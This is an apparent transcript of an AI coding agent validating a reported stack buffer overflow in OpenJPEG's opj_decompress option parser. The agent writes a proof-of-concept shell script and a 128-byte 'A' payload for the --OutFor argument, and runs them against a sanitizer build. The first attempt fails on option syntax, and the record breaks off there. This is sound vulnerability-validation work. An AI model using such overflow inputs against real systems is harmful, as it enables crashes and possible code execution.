+src/bin/jp2/opj_decompress.c:1761:                        parameters.outfile);
+src/bin/jp2/opj_decompress.c:1764:                fprintf(stdout, "[INFO] Generated Outfile %s\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1769:            if (imagetorawl(image, parameters.outfile)) {
+src/bin/jp2/opj_decompress.c:1772:                        parameters.outfile);
+src/bin/jp2/opj_decompress.c:1775:                fprintf(stdout, "[INFO] Generated Outfile %s\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1780:            if (imagetotga(image, parameters.outfile)) {
+src/bin/jp2/opj_decompress.c:1782:                        parameters.outfile);
+src/bin/jp2/opj_decompress.c:1785:                fprintf(stdout, "[INFO] Generated Outfile %s\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1790:            if (imagetopng(image, parameters.outfile)) {
+src/bin/jp2/opj_decompress.c:1792:                        parameters.outfile);
+src/bin/jp2/opj_decompress.c:1795:                fprintf(stdout, "[INFO] Generated Outfile %s\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1803:            fprintf(stderr, "[ERROR] Outfile %s not generated\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1820:            (void)remove(parameters.outfile);    /* ignore return value */
+
+exec
+/bin/bash -lc "find /home/kery-qi/yf/openjpeg/row-validation-output/case-005 -maxdepth 2 -type f -printf '%P\\n' | sort" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+orchestrator.row.json
+prompt.txt
+row.json
+
+exec
+/bin/bash -lc "for f in /home/kery-qi/yf/openjpeg/row-validation-output/case-005/row.json /home/kery-qi/yf/openjpeg/row-validation-output/case-005/orchestrator.row.json; do printf '%s\\n' \""'$f"; sed -n '"'1,80p' \""'$f"; done' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/row-validation-output/case-005/row.json
+{
+  "file": "src/bin/jp2/opj_decompress.c",
+  "function": "parse_cmdline_decoder",
+  "id": "case-005",
+  "type": "Buffer Overflow"
+}
+/home/kery-qi/yf/openjpeg/row-validation-output/case-005/orchestrator.row.json
+{
+  "case_id": "case-005",
+  "row": {
+    "file": "src/bin/jp2/opj_decompress.c",
+    "function": "parse_cmdline_decoder",
+    "id": "case-005",
+    "type": "Buffer Overflow"
+  },
+  "row_number": 5
+}
+
+exec
+/bin/bash -lc "sed -n '620,980p' src/bin/jp2/opj_decompress.c" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+    long_option[2].flag = &(parameters->force_rgb);
+    long_option[3].flag = &(parameters->upsample);
+    long_option[4].flag = &(parameters->split_pnm);
+    long_option[6].flag = &(parameters->quiet);
+    long_option[7].flag = &(parameters->allow_partial);
+    totlen = sizeof(long_option);
+    opj_reset_options_reading();
+    img_fol->set_out_format = 0;
+    do {
+        c = opj_getopt_long(argc, argv, optlist, long_option, totlen);
+        if (c == -1) {
+            break;
+        }
+        switch (c) {
+        case 0: /* long opt with flag */
+            break;
+        case 'i': {         /* input file */
+            char *infile = opj_optarg;
+            parameters->decod_format = infile_format(infile);
+            switch (parameters->decod_format) {
+            case J2K_CFMT:
+                break;
+            case JP2_CFMT:
+                break;
+            case JPT_CFMT:
+                break;
+            case -2:
+                fprintf(stderr,
+                        "!! infile cannot be read: %s !!\n\n",
+                        infile);
+                return 1;
+            default:
+                fprintf(stderr,
+                        "[ERROR] Unknown input file format: %s \n"
+                        "        Known file formats are *.j2k, *.jp2, *.jpc or *.jpt\n",
+                        infile);
+                return 1;
+            }
+            if (opj_strcpy_s(parameters->infile, sizeof(parameters->infile), infile) != 0) {
+                fprintf(stderr, "[ERROR] Path is too long\n");
+                return 1;
+            }
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+
+        case 'o': {         /* output file */
+            char *outfile = opj_optarg;
+            parameters->cod_format = get_file_format(outfile);
+            switch (parameters->cod_format) {
+            case PGX_DFMT:
+            case PXM_DFMT:
+            case BMP_DFMT:
+            case TIF_DFMT:
+            case RAW_DFMT:
+            case RAWL_DFMT:
+            case TGA_DFMT:
+            case PNG_DFMT:
+                break;
+            default:
+                fprintf(stderr,
+                        "Unknown output format image %s [only *.png, *.pnm, *.pgm, *.ppm, *.pgx, *.bmp, *.tif(f), *.raw, *.yuv or *.tga]!!\n",
+                        outfile);
+                return 1;
+            }
+            if (opj_strcpy_s(parameters->outfile, sizeof(parameters->outfile),
+                             outfile) != 0) {
+                fprintf(stderr, "[ERROR] Path is too long\n");
+                return 1;
+            }
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+
+        case 'O': {         /* output format */
+            char outformat[50];
+            char *of = opj_optarg;
+            sprintf(outformat, ".%s", of);
+            img_fol->set_out_format = 1;
+            parameters->cod_format = get_file_format(outformat);
+            switch (parameters->cod_format) {
+            case PGX_DFMT:
+                img_fol->out_format = "pgx";
+                break;
+            case PXM_DFMT:
+                img_fol->out_format = "ppm";
+                break;
+            case BMP_DFMT:
+                img_fol->out_format = "bmp";
+                break;
+            case TIF_DFMT:
+                img_fol->out_format = "tif";
+                break;
+            case RAW_DFMT:
+                img_fol->out_format = "raw";
+                break;
+            case RAWL_DFMT:
+                img_fol->out_format = "rawl";
+                break;
+            case TGA_DFMT:
+                img_fol->out_format = "raw";
+                break;
+            case PNG_DFMT:
+                img_fol->out_format = "png";
+                break;
+            default:
+                fprintf(stderr,
+                        "Unknown output format image %s [only *.png, *.pnm, *.pgm, *.ppm, *.pgx, *.bmp, *.tif(f), *.raw, *.yuv or *.tga]!!\n",
+                        outformat);
+                return 1;
+                break;
+            }
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+
+
+        case 'r': {     /* reduce option */
+            sscanf(opj_optarg, "%u", &(parameters->core.cp_reduce));
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+
+
+        case 'l': {     /* layering option */
+            sscanf(opj_optarg, "%u", &(parameters->core.cp_layer));
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+
+        case 'h':           /* display an help description */
+            decode_help_display();
+            return 1;
+
+        /* ----------------------------------------------------- */
+
+        case 'y': {         /* Image Directory path */
+            img_fol->imgdirpath = (char*)malloc(strlen(opj_optarg) + 1);
+            if (img_fol->imgdirpath == NULL) {
+                return 1;
+            }
+            strcpy(img_fol->imgdirpath, opj_optarg);
+            img_fol->set_imgdir = 1;
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+
+        case 'd': {         /* Input decode ROI */
+            size_t size_optarg = (size_t)strlen(opj_optarg) + 1U;
+            char *ROI_values = (char*) malloc(size_optarg);
+            if (ROI_values == NULL) {
+                fprintf(stderr, "[ERROR] Couldn't allocate memory\n");
+                return 1;
+            }
+            ROI_values[0] = '\0';
+            memcpy(ROI_values, opj_optarg, size_optarg);
+            /*printf("ROI_values = %s [%d / %d]\n", ROI_values, strlen(ROI_values), size_optarg ); */
+            parse_DA_values(ROI_values, &parameters->DA_x0, &parameters->DA_y0,
+                            &parameters->DA_x1, &parameters->DA_y1);
+
+            free(ROI_values);
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+
+        case 't': {         /* Input tile index */
+            sscanf(opj_optarg, "%u", &parameters->tile_index);
+            parameters->nb_tile_to_decode = 1;
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+
+        case 'x': {         /* Creation of index file */
+            if (opj_strcpy_s(parameters->indexfilename, sizeof(parameters->indexfilename),
+                             opj_optarg) != 0) {
+                fprintf(stderr, "[ERROR] Path is too long\n");
+                return 1;
+            }
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+        case 'p': { /* Force precision */
+            if (!parse_precision(opj_optarg, parameters)) {
+                return 1;
+            }
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+        case 'c': { /* Components */
+            const char* iter = opj_optarg;
+            while (1) {
+                parameters->numcomps ++;
+                parameters->comps_indices = (OPJ_UINT32*) realloc(
+                                                parameters->comps_indices,
+                                                parameters->numcomps * sizeof(OPJ_UINT32));
+                parameters->comps_indices[parameters->numcomps - 1] =
+                    (OPJ_UINT32) atoi(iter);
+                iter = strchr(iter, ',');
+                if (iter == NULL) {
+                    break;
+                }
+                iter ++;
+            }
+        }
+        break;
+            /* ----------------------------------------------------- */
+
+            /* UniPG>> */
+#ifdef USE_JPWL
+
+        case 'W': {         /* activate JPWL correction */
+            char *token = NULL;
+
+            token = strtok(opj_optarg, ",");
+            while (token != NULL) {
+
+                /* search expected number of components */
+                if (*token == 'c') {
+
+                    static int compno;
+
+                    compno = JPWL_EXPECTED_COMPONENTS; /* predefined no. of components */
+
+                    if (sscanf(token, "c=%d", &compno) == 1) {
+                        /* Specified */
+                        if ((compno < 1) || (compno > 256)) {
+                            fprintf(stderr, "ERROR -> invalid number of components c = %d\n", compno);
+                            return 1;
+                        }
+                        parameters->jpwl_exp_comps = compno;
+
+                    } else if (!strcmp(token, "c")) {
+                        /* default */
+                        parameters->jpwl_exp_comps = compno; /* auto for default size */
+
+                    } else {
+                        fprintf(stderr, "ERROR -> invalid components specified = %s\n", token);
+                        return 1;
+                    };
+                }
+
+                /* search maximum number of tiles */
+                if (*token == 't') {
+
+                    static int tileno;
+
+                    tileno = JPWL_MAXIMUM_TILES; /* maximum no. of tiles */
+
+                    if (sscanf(token, "t=%d", &tileno) == 1) {
+                        /* Specified */
+                        if ((tileno < 1) || (tileno > JPWL_MAXIMUM_TILES)) {
+                            fprintf(stderr, "ERROR -> invalid number of tiles t = %d\n", tileno);
+                            return 1;
+                        }
+                        parameters->jpwl_max_tiles = tileno;
+
+                    } else if (!strcmp(token, "t")) {
+                        /* default */
+                        parameters->jpwl_max_tiles = tileno; /* auto for default size */
+
+                    } else {
+                        fprintf(stderr, "ERROR -> invalid tiles specified = %s\n", token);
+                        return 1;
+                    };
+                }
+
+                /* next token or bust */
+                token = strtok(NULL, ",");
+            };
+            parameters->jpwl_correct = OPJ_TRUE;
+            if (!(parameter->quiet)) {
+                fprintf(stdout, "JPWL correction capability activated\n");
+                fprintf(stdout, "- expecting %d components\n", parameters->jpwl_exp_comps);
+            }
+        }
+        break;
+#endif /* USE_JPWL */
+        /* <<UniPG */
+
+        /* ----------------------------------------------------- */
+        case 'T': { /* Number of threads */
+            if (strcmp(opj_optarg, "ALL_CPUS") == 0) {
+                parameters->num_threads = opj_get_num_cpus();
+                if (parameters->num_threads == 1) {
+                    parameters->num_threads = 0;
+                }
+            } else {
+                sscanf(opj_optarg, "%d", &parameters->num_threads);
+            }
+        }
+        break;
+
+        /* ----------------------------------------------------- */
+
+        default:
+            fprintf(stderr, "[WARNING] An invalid option has been ignored.\n");
+            break;
+        }
+    } while (c != -1);
+
+    /* check for possible errors */
+    if (img_fol->set_imgdir == 1) {
+        if (!(parameters->infile[0] == 0)) {
+            fprintf(stderr, "[ERROR] options -ImgDir and -i cannot be used together.\n");
+            return 1;
+        }
+        if (img_fol->set_out_format == 0) {
+            fprintf(stderr,
+                    "[ERROR] When -ImgDir is used, -OutFor <FORMAT> must be used.\n");
+            fprintf(stderr, "Only one format allowed.\n"
+                    "Valid format are PGM, PPM, PNM, PGX, BMP, TIF, TIFF, RAW, YUV, and TGA.\n");
+            return 1;
+        }
+        if (!((parameters->outfile[0] == 0))) {
+            fprintf(stderr, "[ERROR] options -ImgDir and -o cannot be used together.\n");
+            return 1;
+        }
+    } else {
+        if ((parameters->infile[0] == 0) || (parameters->outfile[0] == 0)) {
+            fprintf(stderr, "[ERROR] Required parameters are missing\n"
+                    "Example: %s -i image.j2k -o image.pgm\n", argv[0]);
+            fprintf(stderr, "   Help: %s -h\n", argv[0]);
+            return 1;
+        }
+    }
+
+    return 0;
+}
+
+/* -------------------------------------------------------------------------- */
+/**
+ * Parse decoding area input values
+ * separator = ","
+ */
+/* -------------------------------------------------------------------------- */
+int parse_DA_values(char* inArg, unsigned int *DA_x0, unsigned int *DA_y0,
+                    unsigned int *DA_x1, unsigned int *DA_y1)
+{
+    int it = 0;
+    int values[4];
+    char delims[] = ",";
+    char *result = NULL;
+    result = strtok(inArg, delims);
+
+    while ((result != NULL) && (it < 4)) {
+        values[it] = atoi(result);
+        result = strtok(NULL, delims);
+        it++;
+    }
+
+    if (it != 4) {
+
+exec
+/bin/bash -lc "sed -n '1,140p' src/bin/jp2/CMakeLists.txt" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+# Build the demo app, small examples
+
+# First thing define the common source:
+set(common_SRCS
+  convert.c
+  convert.h
+  convertbmp.c
+  index.c
+  index.h
+  ${OPENJPEG_SOURCE_DIR}/src/bin/common/color.c
+  ${OPENJPEG_SOURCE_DIR}/src/bin/common/color.h
+  ${OPENJPEG_SOURCE_DIR}/src/bin/common/opj_getopt.c
+  ${OPENJPEG_SOURCE_DIR}/src/bin/common/opj_getopt.h
+  ${OPENJPEG_SOURCE_DIR}/src/bin/common/opj_string.h
+  )
+
+if(OPJ_HAVE_LIBTIFF)
+	list(APPEND common_SRCS converttif.c)
+endif()
+if(OPJ_HAVE_LIBPNG)
+	list(APPEND common_SRCS convertpng.c)
+endif()
+
+# Headers file are located here:
+include_directories(
+  ${OPENJPEG_BINARY_DIR}/src/lib/openjp2 # opj_config.h
+  ${OPENJPEG_BINARY_DIR}/src/bin/common # opj_apps_config.h
+  ${OPENJPEG_SOURCE_DIR}/src/lib/openjp2
+  ${OPENJPEG_SOURCE_DIR}/src/bin/common
+  ${LCMS_INCLUDE_DIRNAME}
+  ${Z_INCLUDE_DIRNAME}
+  ${PNG_INCLUDE_DIRNAME}
+  ${TIFF_INCLUDE_DIRNAME}
+  )
+
+if(WIN32)
+  if(BUILD_SHARED_LIBS)
+    add_definitions(-DOPJ_EXPORTS)
+  else()
+    add_definitions(-DOPJ_STATIC)
+  endif()
+endif()
+
+# Loop over all executables:
+foreach(exe opj_decompress opj_compress opj_dump)
+  add_executable(${exe} ${exe}.c ${common_SRCS})
+  target_compile_options(${exe} PRIVATE ${OPENJP2_COMPILE_OPTIONS})
+  target_link_libraries(${exe} ${OPENJPEG_LIBRARY_NAME}
+    ${PNG_LIBNAME} ${TIFF_LIBNAME} ${LCMS_LIBNAME}
+    )
+  # To support universal exe:
+  if(ZLIB_FOUND AND APPLE)
+    target_link_libraries(${exe} z)
+  else(ZLIB_FOUND AND APPLE)
+    target_link_libraries(${exe} ${Z_LIBNAME})
+  endif()
+
+  # On unix you need to link to the math library:
+  if(UNIX)
+    target_link_libraries(${exe} m)
+    IF("${CMAKE_SYSTEM_NAME}" MATCHES "Linux")
+      target_link_libraries(${exe} rt)
+    endif()
+  endif()
+  # Install exe
+  install(TARGETS ${exe}
+    EXPORT OpenJPEGTargets
+    DESTINATION ${CMAKE_INSTALL_BINDIR} COMPONENT Applications
+  )
+  if(OPJ_USE_DSYMUTIL)
+    add_custom_command(TARGET ${exe} POST_BUILD
+    COMMAND "dsymutil" "$<TARGET_FILE:${exe}>"
+    COMMENT "dsymutil $<TARGET_FILE:${exe}>"
+    DEPENDS ${exe})
+  endif()
+endforeach()
+
+if(BUILD_DOC)
+# Install man pages
+install(
+  FILES       ${OPENJPEG_SOURCE_DIR}/doc/man/man1/opj_compress.1
+              ${OPENJPEG_SOURCE_DIR}/doc/man/man1/opj_decompress.1
+              ${OPENJPEG_SOURCE_DIR}/doc/man/man1/opj_dump.1
+  DESTINATION ${CMAKE_INSTALL_MANDIR}/man1)
+#
+endif()
+
+codex
+The likely vulnerable sink is `sprintf(outformat, ".%s", of)` in `parse_cmdline_decoder`: `outformat` is a 50-byte stack buffer, while the `--OutFor` argument is unbounded. Since this source is compiled directly into `opj_decompress`, the confirmation path is an executable PoC, not a custom harness.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py init --repo /home/kery-qi/yf/openjpeg --binary /home/kery-qi/yf/openjpeg/build/bin/opj_decompress --record /home/kery-qi/yf/openjpeg/row-validation-output/case-005/row.json --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+initialized /home/kery-qi/yf/openjpeg/row-validation-output/case-005
+case: case-005
+
+codex
+I’m adding a minimal PoC runner and an argument payload file under the case output. The runner only invokes the sanitizer-built `opj_decompress` executable with an oversized `--OutFor` value, which reaches the parser before any image decoding is needed.
+apply patch
+patch: completed
+/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs/outfor_128.txt
+/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..020a0864b05163492170da73f28791ed5b4a4cac
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress --OutFor "$payload"
+
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..020a0864b05163492170da73f28791ed5b4a4cac
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress --OutFor "$payload"
+
+codex
+Now I’m running the PoC through the skill helper so the sanitizer environment, stdout/stderr, exit code, and run metadata are captured in `runs/`.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --timeout 10 -- bash pocs/run_outfor_overflow.sh' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts",
+  "classification": {
+    "findings": [],
+    "sanitizer_detected": false,
+    "sanitizers": []
+  },
+  "command": [
+    "bash",
+    "pocs/run_outfor_overflow.sh"
+  ],
+  "cwd": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005",
+  "duration_seconds": 0.010273,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": 1,
+  "finished_utc": "2026-06-03T17:34:39.773519+00:00",
+  "id": "case-005",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs",
+  "started_utc": "2026-06-03T17:34:39.763246+00:00",
+  "stderr": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173439Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173439Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 10.0
+}
+
+exec
+/bin/bash -lc "sha256sum /home/kery-qi/yf/openjpeg/build/bin/opj_decompress /home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs/outfor_128.txt && nl -ba src/bin/jp2/opj_decompress.c | sed -n '660,710p'" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+80c40c53e9f7d1eee58e402901ba44848a07e073b0facfe73535d52c6712bc7c  /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
+63af390d9b5d360782708d94d00f7832ee0b296e0988340fdce06b7e8a6b6024  /home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs/outfor_128.txt
+   660	                return 1;
+   661	            }
+   662	        }
+   663	        break;
+   664	
+   665	        /* ----------------------------------------------------- */
+   666	
+   667	        case 'o': {         /* output file */
+   668	            char *outfile = opj_optarg;
+   669	            parameters->cod_format = get_file_format(outfile);
+   670	            switch (parameters->cod_format) {
+   671	            case PGX_DFMT:
+   672	            case PXM_DFMT:
+   673	            case BMP_DFMT:
+   674	            case TIF_DFMT:
+   675	            case RAW_DFMT:
+   676	            case RAWL_DFMT:
+   677	            case TGA_DFMT:
+   678	            case PNG_DFMT:
+   679	                break;
+   680	            default:
+   681	                fprintf(stderr,
+   682	                        "Unknown output format image %s [only *.png, *.pnm, *.pgm, *.ppm, *.pgx, *.bmp, *.tif(f), *.raw, *.yuv or *.tga]!!\n",
+   683	                        outfile);
+   684	                return 1;
+   685	            }
+   686	            if (opj_strcpy_s(parameters->outfile, sizeof(parameters->outfile),
+   687	                             outfile) != 0) {
+   688	                fprintf(stderr, "[ERROR] Path is too long\n");
+   689	                return 1;
+   690	            }
+   691	        }
+   692	        break;
+   693	
+   694	        /* ----------------------------------------------------- */
+   695	
+   696	        case 'O': {         /* output format */
+   697	            char outformat[50];
+   698	            char *of = opj_optarg;
+   699	            sprintf(outformat, ".%s", of);
+   700	            img_fol->set_out_format = 1;
+   701	            parameters->cod_format = get_file_format(outformat);
+   702	            switch (parameters->cod_format) {
+   703	            case PGX_DFMT:
+   704	                img_fol->out_format = "pgx";
+   705	                break;
+   706	            case PXM_DFMT:
+   707	                img_fol->out_format = "ppm";
+   708	                break;
+   709	            case BMP_DFMT:
+   710	                img_fol->out_format = "bmp";
+
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..020a0864b05163492170da73f28791ed5b4a4cac
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress --OutFor "$payload"
+
+codex
+The first run exited normally with an error status and no sanitizer report, which means the argument form likely did not enter the long-option branch as expected. I’m checking the captured stderr and getopt behavior, then I’ll adjust the executable invocation rather than switching to a harness.
+exec
+/bin/bash -lc 'rg -n "opj_getopt_long|OutFor|REQ_ARG|long_option|optarg" src/bin/common/opj_getopt.c src/bin/common/opj_getopt.h src/bin/jp2/opj_decompress.c' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+src/bin/jp2/opj_decompress.c:193:            "  -OutFor <PBM|PGM|PPM|PNM|PAM|PGX|PNG|BMP|TIF|TIFF|RAW|YUV|RAWL|TGA>\n"
+src/bin/jp2/opj_decompress.c:202:            "    Currently accepts formats specified above (see OutFor option)\n"
+src/bin/jp2/opj_decompress.c:600:    opj_option_t long_option[] = {
+src/bin/jp2/opj_decompress.c:601:        {"ImgDir",    REQ_ARG, NULL, 'y'},
+src/bin/jp2/opj_decompress.c:602:        {"OutFor",    REQ_ARG, NULL, 'O'},
+src/bin/jp2/opj_decompress.c:606:        {"threads",   REQ_ARG, NULL, 'T'},
+src/bin/jp2/opj_decompress.c:620:    long_option[2].flag = &(parameters->force_rgb);
+src/bin/jp2/opj_decompress.c:621:    long_option[3].flag = &(parameters->upsample);
+src/bin/jp2/opj_decompress.c:622:    long_option[4].flag = &(parameters->split_pnm);
+src/bin/jp2/opj_decompress.c:623:    long_option[6].flag = &(parameters->quiet);
+src/bin/jp2/opj_decompress.c:624:    long_option[7].flag = &(parameters->allow_partial);
+src/bin/jp2/opj_decompress.c:625:    totlen = sizeof(long_option);
+src/bin/jp2/opj_decompress.c:629:        c = opj_getopt_long(argc, argv, optlist, long_option, totlen);
+src/bin/jp2/opj_decompress.c:637:            char *infile = opj_optarg;
+src/bin/jp2/opj_decompress.c:668:            char *outfile = opj_optarg;
+src/bin/jp2/opj_decompress.c:698:            char *of = opj_optarg;
+src/bin/jp2/opj_decompress.c:741:            sscanf(opj_optarg, "%u", &(parameters->core.cp_reduce));
+src/bin/jp2/opj_decompress.c:749:            sscanf(opj_optarg, "%u", &(parameters->core.cp_layer));
+src/bin/jp2/opj_decompress.c:762:            img_fol->imgdirpath = (char*)malloc(strlen(opj_optarg) + 1);
+src/bin/jp2/opj_decompress.c:766:            strcpy(img_fol->imgdirpath, opj_optarg);
+src/bin/jp2/opj_decompress.c:774:            size_t size_optarg = (size_t)strlen(opj_optarg) + 1U;
+src/bin/jp2/opj_decompress.c:775:            char *ROI_values = (char*) malloc(size_optarg);
+src/bin/jp2/opj_decompress.c:781:            memcpy(ROI_values, opj_optarg, size_optarg);
+src/bin/jp2/opj_decompress.c:782:            /*printf("ROI_values = %s [%d / %d]\n", ROI_values, strlen(ROI_values), size_optarg ); */
+src/bin/jp2/opj_decompress.c:793:            sscanf(opj_optarg, "%u", &parameters->tile_index);
+src/bin/jp2/opj_decompress.c:802:                             opj_optarg) != 0) {
+src/bin/jp2/opj_decompress.c:811:            if (!parse_precision(opj_optarg, parameters)) {
+src/bin/jp2/opj_decompress.c:819:            const char* iter = opj_optarg;
+src/bin/jp2/opj_decompress.c:843:            token = strtok(opj_optarg, ",");
+src/bin/jp2/opj_decompress.c:911:            if (strcmp(opj_optarg, "ALL_CPUS") == 0) {
+src/bin/jp2/opj_decompress.c:917:                sscanf(opj_optarg, "%d", &parameters->num_threads);
+src/bin/jp2/opj_decompress.c:938:                    "[ERROR] When -ImgDir is used, -OutFor <FORMAT> must be used.\n");
+src/bin/common/opj_getopt.h:14:#define REQ_ARG 1
+src/bin/common/opj_getopt.h:21:extern char *opj_optarg;
+src/bin/common/opj_getopt.h:24:extern int opj_getopt_long(int argc, char * const argv[], const char *optstring,
+src/bin/common/opj_getopt.c:50:char *opj_optarg;          /* argument associated with option */
+src/bin/common/opj_getopt.c:104:        opj_optarg = NULL;
+src/bin/common/opj_getopt.c:110:            opj_optarg = place;
+src/bin/common/opj_getopt.c:123:            opj_optarg = nargv[opj_optind];
+src/bin/common/opj_getopt.c:132:int opj_getopt_long(int argc, char * const argv[], const char *optstring,
+src/bin/common/opj_getopt.c:188:                        opj_optarg = argv[opj_optind + 1];
+src/bin/common/opj_getopt.c:189:                        if (opj_optarg) {
+src/bin/common/opj_getopt.c:190:                            if (opj_optarg[0] ==
+src/bin/common/opj_getopt.c:198:                        if (!opj_optarg && o->has_arg == 1) { /* no argument there */
+src/bin/common/opj_getopt.c:234:                            argv[opj_optind][lastofs + 2]) { /* "-foo", return "oo" as opj_optarg */
+src/bin/common/opj_getopt.c:235:                        if (!*(opj_optarg = argv[opj_optind] + lastofs + 2)) {
+src/bin/common/opj_getopt.c:236:                            opj_optarg = 0;
+src/bin/common/opj_getopt.c:240:                    opj_optarg = argv[opj_optind + 1];
+src/bin/common/opj_getopt.c:241:                    if (opj_optarg) {
+src/bin/common/opj_getopt.c:242:                        if (opj_optarg[0] ==
+src/bin/common/opj_getopt.c:251:                    if (!opj_optarg) {  /* missing argument */
+
+exec
+/bin/bash -lc "sed -n '1,220p' /home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173439Z.stderr.txt && sed -n '1,80p' /home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173439Z.stdout.txt" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+Invalid option -OutFor
+[WARNING] An invalid option has been ignored.
+[ERROR] Required parameters are missing
+Example: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -i image.j2k -o image.pgm
